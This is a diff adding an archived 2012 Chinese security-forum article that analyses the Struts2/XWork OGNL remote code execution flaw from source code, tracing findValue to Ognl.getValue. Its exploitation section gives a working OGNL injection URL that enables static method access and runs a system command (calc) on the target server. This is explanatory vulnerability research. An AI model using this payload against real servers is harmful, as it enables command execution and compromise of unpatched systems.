@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Struts2漏洞浅析之Ongl代码执行分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Struts2漏洞浅析之Ongl代码执行分析</h1>
+
+<div class="meta">
+
+作者：唐门三少
+
+<br>
+
+发布时间：2012-12-09 13:38:46
+
+<br>
+
+浏览：3414
+
+&nbsp;&nbsp;
+
+评论：8
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Struts2漏洞浅析之Ongl代码执行分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-09 13:38:46</span>
+<span class="meta_comments"><a href="articles-21166.html#comments">8</a></span>
+                        <span class="meta_author"><a href="members-profile-5945.html" title="唐门三少" rel="author" class="article-meta-data"><i class="fa fa-user"></i>唐门三少</a></span>
+                        <span class="meta_eyes">3414</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong><font size="4">0x01 简述</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;2010年7月exploitdb爆出的《Struts2/XWork &lt; 2.2.0 Remote Command Execution Vulnerability》，可以称之为神一样的漏洞，攻击者只要构造出合适的语句，就有很大的几率获得系统权限（System或者root，因为tomcat默认都会以这样的权限运行），而且时至今日存在这个漏洞的网站仍然大有存在。本文将从源码层面简单的分析这个漏洞形成的根本原因。<br>
+<strong><font size="4">0x02 Ognl表达式实现代码执行</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;Ognl表达式是一种基于Java的功能强大的表达式。通过使用它，我们能够通过表达式存取Java对象树中的任意属性和调用Java对象树的方法，可以轻松解决在数据流转的过程中所碰到的各种问题。但是在实际使用中，编程人员更多使用的是Ognl的数据流转传输的功能，却忘记了Ognl表达式可以执行Java代码的功能。下面我们来通过一个常用的方法来看下它的实现过程。<div id="code0"><pre><code class="java">public class Login extends ActionSupport{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; public String execute() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ActionContext AC = ActionContext.getContext();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; Map Parameters = (Map)AC.getParameters();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; String[] username = (String[])Parameters.get("username");&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; System.out.println(AC.getValueStack().findValue(username[0]));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return SUCCESS;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}</code></pre></div>上面这段代码是我自己搭建的一个Struts2实现的简单java web功能的action部分的代码，具体功能就是，获得用户提交的username参数，然后从值栈（Value Stack）中找到符合参数值的内容，并打印。红色字体部分的findValue方法是关键点，下面我将在这句代码中加上断点，来跟踪分析它的行为。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;跟踪进入OgnlValueStack文件中的findValue(String expr)方法，关键代码如下：<div id="code1"><pre><code class="java">Object value = ognlUtil.getValue(expr, context, root);</code></pre></div>继续深入追踪进入OgnlUtil文件，看到如下代码：<div id="code2"><pre><code class="java">public Object getValue(String name, Map context, Object root) throws OgnlException {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return Ognl.getValue(compile(name), context, root);<br>
+&nbsp; &nbsp; }</code></pre></div>红色部分为Ognl类自带的方法，其作用是根据表达式（参数1），在上下文（参数2）和指定类中（参数3）查找响应的内容，并返回，若没有则返回空。在查询的过程中，表达式会被执行，这使得攻击者有可乘之机，可以利用这个方法来执行一些恶意的行为。<br>
+<strong><font size="4">0x03利用实现</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;还是使用之前部分构造的代码，搭建一个可以用于web交互的测试平台。通过传递名为username的参数来看下这个函数的威力。提交如下url：<div id="code3"><pre><code class="php">http://target:8080/Login.action?username='#_memberAccess["allowStaticMethodAccess"]=true,@java.lang.Runtime@getRuntime().exec('calc'))'</code></pre></div>在目标服务器中，弹出了计算器<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/121209133623f706bfd83410eb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/121209133623f706bfd83410eb.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;我们所传递的内容被作为参数传递给了AC.getValueStack().findValue，之后它的内容便被执行了。解释下传入的语句作用，首先是给#_memberAccess["allowStaticMethodAccess"]变量赋予true值，这个变量是Xwork用于管理Ognl权限类中的成员，它控制Ognl是否可以执行Java的静态方法。第二句调用Java方法执行系统调用，“@”是Ognl调用Java静态方法的标识。<br>
+<strong><font size="4">0x04总结</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;Ognl被用户Xwork和Struts框架的核心代码中，在这些框架中很多地方都存在findValue的调用，例如：Struts的校验框架，如果类型不匹配则默认也会调用findValue函数来检索用户输入的内容。2010年爆出的Struts2远程代码执行和其之后出现的代码执行问题，都和这个函数有关系。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;findValue函数很像是PHP中的eval、assert函数，可以造成代码执行，但又是必须存在的函数。看Struts和Xwork修补它们漏洞的补丁也是，去对用户输入的内容进行过滤或检验。这方面的漏洞没有被大范围的发现和发掘，个人认为主要原因是因为，使用这些框架进行开发的源码大多是闭源的，外界很难获得，所以少有人去审计。但是，它的威胁性极其强大，本篇文章所涉及的不过是九牛一毛，相对于已经有完善审计方法的PHP，Java Web还算得上是尚未开发的处女地。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/45_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5945.html"><span>唐门三少</span></a><span class="posts">17篇文章</span><span class="posts">105篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/iamtang3" target="_blank"></a><li><a href="http://weibo.com/iamtang3" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/iamtang3" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
